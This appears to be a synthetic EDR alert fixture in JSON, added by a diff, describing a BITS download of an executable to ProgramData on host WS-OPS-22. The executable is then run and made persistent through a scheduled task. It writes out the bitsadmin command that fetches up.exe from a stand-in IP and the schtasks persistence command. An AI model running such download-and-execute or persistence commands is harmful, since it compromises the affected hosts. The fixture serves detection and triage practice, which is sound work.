@@ -1,0 +1,62 @@
+{
+ "alert_id": "HOLD-05",
+ "title": "BITS transfer to ProgramData followed by execution and a scheduled task",
+ "source": "EDR",
+ "host": "WS-OPS-22",
+ "description": "bitsadmin downloaded an executable that then ran.",
+ "process_events": [
+  {
+   "timestamp": "2026-11-10T14:00:00Z",
+   "pid": 2000,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\ochen"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:10Z",
+   "pid": 7300,
+   "ppid": 2000,
+   "image": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "cmd.exe",
+   "user": "CORP\\ochen"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:20Z",
+   "pid": 7310,
+   "ppid": 7300,
+   "image": "C:\\Windows\\System32\\bitsadmin.exe",
+   "command_line": "bitsadmin /transfer upd /download /priority high http://203.0.113.140/up.exe C:\\ProgramData\\up.exe",
+   "user": "CORP\\ochen"
+  },
+  {
+   "timestamp": "2026-11-10T14:01:00Z",
+   "pid": 7320,
+   "ppid": 7300,
+   "image": "C:\\ProgramData\\up.exe",
+   "command_line": "C:\\ProgramData\\up.exe",
+   "user": "CORP\\ochen"
+  },
+  {
+   "timestamp": "2026-11-10T14:01:10Z",
+   "pid": 7330,
+   "ppid": 7300,
+   "image": "C:\\Windows\\System32\\schtasks.exe",
+   "command_line": "schtasks /create /tn Updater /tr C:\\ProgramData\\up.exe /sc daily /f",
+   "user": "CORP\\ochen"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-11-10T14:00:21Z",
+   "pid": 7310,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "203.0.113.140",
+   "dst_port": 80,
+   "protocol": "tcp",
+   "bytes_out": 400,
+   "bytes_in": 250000,
+   "domain": null
+  }
+ ]
+}
